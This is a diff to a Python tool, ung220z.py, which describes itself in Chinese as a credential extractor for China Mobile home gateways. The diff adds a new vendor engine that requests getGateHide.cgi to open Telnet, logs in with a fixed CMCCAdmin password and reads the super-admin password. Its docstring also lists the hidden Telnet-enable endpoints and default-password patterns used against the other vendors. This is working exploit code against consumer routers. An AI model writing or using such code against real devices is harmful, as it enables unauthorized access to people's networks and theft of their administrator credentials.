@@ -5,12 +5,13 @@ ung220z.py —— UNG220Z / Unionman 中国移动网关 凭据提取工具
 
 流程
   1. 询问网关地址
-  2. 自动识别固件家族（中兴 .gch / 烽火 / 华为 / 九联 HSAN），不在支持范围则提示退出
+  2. 自动识别固件家族（中兴 .gch / 烽火 / 华为 / 九联 HSAN / 兆能），不在支持范围则提示退出
   3. 按家族分发到对应引擎：
        中兴 → telnet.gch 开 Telnet → Telnet 登录 → sidbg 解密 → 提凭据
        烽火 → telnetenable.cgi?key=<MAC> → admin/Fh@<MAC后6位> → show admin_pwd
        华为 → 探测 /cu.html 与 / → 登录 → 尝试开 Telnet
        九联 → HSAN webcmcc 引擎（DH 会话密钥）
+       兆能 → getGateHide.cgi 开 Telnet → CMCCAdmin 固定口令 → tcapi 读超密
   4. 按 [HH:MM:SS] TAG 格式打印日志，并落盘
 
 用法
@@ -573,6 +574,7 @@ FAMILY_LABELS = {
     "fiberhome": "烽火（FiberHome）",
     "huawei": "华为（ssmp / CtcApp）",
     "hsan": "九联（HSAN webcmcc）",
+    "zhaoneng": "兆能/吉比特（Boa + getGateHide.cgi）",
 }
 
 
@@ -600,6 +602,15 @@ def detect_family(ip, timeout=8):
         return "huawei", "华为 ssmp / CtcApp"
     if "cgi-bin/luci" in joined and 8080 in ports:
         return "zte", "天翼网关 LuCI，原生界面在 8080"
+    # 兆能/吉比特移动定制：首页是 Boa 的 401 Login，无 .gch 特征，
+    # 闸门页是唯一可靠指纹；访问它会顺带开启 Telnet（即后续流程所需）
+    if 80 in ports:
+        try:
+            gate = http_get("http://%s/cgi-bin/getGateHide.cgi" % ip, timeout=timeout)
+            if "Family GateWay" in gate:
+                return "zhaoneng", "兆能/吉比特（Boa + getGateHide.cgi）"
+        except Exception:
+            pass
     return "unknown", "未匹配已知框架"
 
 
@@ -671,6 +682,21 @@ def run_hsan(ip, a):
         sys.argv = old
 
 
+def run_zhaoneng(ip, a):
+    try:
+        from ontkit import zhaoneng
+    except ImportError:
+        log("WARN", "缺少 ontkit 目录，无法处理兆能设备")
+        return 8
+    log("INFO", "使用兆能/吉比特引擎（getGateHide.cgi）")
+    got = zhaoneng.run(ip, 80, a.timeout)
+    if not got:
+        log("WARN", "兆能流程未成功")
+        return 4
+    log("DATA", "Web 超管账号 %s / %s" % got)
+    return 0
+
+
 # ─────────────────────────────── 主流程 ───────────────────────────────
 
 
@@ -728,6 +754,8 @@ def main():
             return run_huawei(ip, a)
         if fam == "hsan":
             return run_hsan(ip, a)
+        if fam == "zhaoneng":
+            return run_zhaoneng(ip, a)
 
         # ── 中兴 .gch：继续原有流程 ──
         log("INFO", "使用中兴 .gch 引擎")
